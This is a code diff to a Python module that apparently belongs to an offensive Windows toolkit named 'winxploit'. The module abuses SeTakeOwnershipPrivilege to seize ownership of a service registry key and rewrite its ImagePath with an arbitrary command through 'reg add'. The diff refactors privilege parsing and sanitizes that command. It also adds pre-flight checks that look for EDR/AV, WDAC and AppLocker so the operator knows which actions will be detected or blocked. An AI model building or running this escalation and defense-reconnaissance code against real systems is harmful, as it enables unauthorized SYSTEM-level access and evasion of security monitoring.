@@ -30,6 +30,7 @@ MITRE ATT&CK: T1222.001 (File and Directory Permissions Modification:
 
 from __future__ import annotations
 
+import logging
 import re
 from datetime import UTC, datetime
 from typing import Any
@@ -48,6 +49,14 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_applocker_status,
+    check_edr_presence,
+    check_wdac_status,
+)
+from winxploit.utils.locale import parse_whoami_priv, sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -146,14 +155,16 @@ class SeTakeOwnershipAbuse(BaseModule):
                     details="Unable to enumerate token privileges",
                 )
 
-            state = self._parse_privilege_state(
-                stdout, "SeTakeOwnershipPrivilege"
+            privs = parse_whoami_priv(stdout)
+            priv_match = next(
+                (p for p in privs if p.name == "SeTakeOwnershipPrivilege"),
+                None,
             )
-            if state is None:
+            if priv_match is None:
                 return CheckResult.not_vulnerable(
                     details="SeTakeOwnershipPrivilege is not present in the current token",
                 )
-            if state.lower() != "enabled":
+            if not priv_match.enabled:
                 return CheckResult(
                     vulnerable=True,
                     confidence=0.5,
@@ -234,12 +245,17 @@ class SeTakeOwnershipAbuse(BaseModule):
                     output="\n".join(output_lines),
                 )
 
-            state = self._parse_privilege_state(
-                stdout, "SeTakeOwnershipPrivilege"
+            privs = parse_whoami_priv(stdout)
+            priv_match = next(
+                (p for p in privs if p.name == "SeTakeOwnershipPrivilege"),
+                None,
             )
-            if state is None or state.lower() != "enabled":
+            if priv_match is None or not priv_match.enabled:
                 return ModuleResult.failure(
-                    error=f"SeTakeOwnershipPrivilege is not enabled (state={state!r})",
+                    error=(
+                        f"SeTakeOwnershipPrivilege is not enabled "
+                        f"(present={priv_match is not None})"
+                    ),
                     output="\n".join(output_lines),
                 )
             output_lines.append("[+] SeTakeOwnershipPrivilege is Enabled")
@@ -348,6 +364,56 @@ class SeTakeOwnershipAbuse(BaseModule):
 
         return success
 
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check for EDR, WDAC, and AppLocker before exploitation.
+
+        Ownership changes, ACL modifications, and file/registry overwrites
+        are heavily monitored operations that EDR products will detect.
+        """
+        warnings: list[str] = []
+
+        # Check for EDR/AV products
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV detected: {', '.join(edr_products)}. "
+                    "Ownership changes and ACL modifications are heavily "
+                    "monitored and likely to trigger alerts."
+                )
+        except Exception:
+            pass
+
+        # Check WDAC (blocks unsigned binaries from executing)
+        try:
+            wdac_active = await check_wdac_status(session)
+            if wdac_active:
+                warnings.append(
+                    "WDAC (Windows Defender Application Control) is ENFORCING. "
+                    "Replaced binaries may be blocked from executing "
+                    "if they are not signed or do not match CI policy."
+                )
+        except Exception:
+            pass
+
+        # Check AppLocker
+        try:
+            applocker_enabled, applocker_rules = await check_applocker_status(
+                session
+            )
+            if applocker_enabled:
+                rule_summary = ", ".join(
+                    f"{k}={v}" for k, v in applocker_rules.items()
+                )
+                warnings.append(
+                    f"AppLocker is ENFORCING (rules: {rule_summary}). "
+                    "Payload execution may be blocked by DLL or Exe rules."
+                )
+        except Exception:
+            pass
+
+        return warnings
+
     # ======================================================================
     # Abuse implementations
     # ======================================================================
@@ -455,14 +521,25 @@ class SeTakeOwnershipAbuse(BaseModule):
         """Take ownership of a registry key and modify its value."""
         artifacts: list[Artifact] = []
 
+        # Sanitize COMMAND to prevent injection into reg add
+        try:
+            safe_command = sanitize_command_arg(command)
+        except ValueError as exc:
+            return {
+                "success": False,
+                "error": f"COMMAND contains unsafe characters: {exc}",
+            }, artifacts
+
         # Step 1: Take ownership via PowerShell
         output_lines.append(f"[*] Taking ownership of registry key: {target_key}")
 
-        # Determine HKLM vs HKCU prefix for PowerShell
+        # Determine PowerShell registry path prefix
         if target_key.upper().startswith("HKLM\\"):
-            "HKLM:\\" + target_key[5:]
+            ps_reg_path = "HKLM:\\" + target_key[5:]
         elif target_key.upper().startswith("HKCU\\"):
-            "HKCU:\\" + target_key[5:]
+            ps_reg_path = "HKCU:\\" + target_key[5:]
+        else:
+            ps_reg_path = target_key
 
         # Extract the subkey path (strip HKLM\ prefix if present)
         hklm_prefix = "HKLM\\"
@@ -522,7 +599,7 @@ class SeTakeOwnershipAbuse(BaseModule):
         stdout, stderr, rc = await self._exec(
             session,
             f'reg add "{target_key}" /v ImagePath /t REG_EXPAND_SZ '
-            f'/d "{command}" /f',
+            f'/d "{safe_command}" /f',
         )
 
         if rc != 0:
@@ -551,13 +628,3 @@ class SeTakeOwnershipAbuse(BaseModule):
             )
         return (str(result) if result else "", "", 0)
 
-    @staticmethod
-    def _parse_privilege_state(whoami_output: str, privilege: str) -> str | None:
-        """Return the state string for *privilege* or ``None`` if absent."""
-        for line in whoami_output.splitlines():
-            stripped = line.strip()
-            if stripped.startswith(privilege):
-                parts = stripped.split()
-                if len(parts) >= 2:
-                    return parts[-1]
-        return None
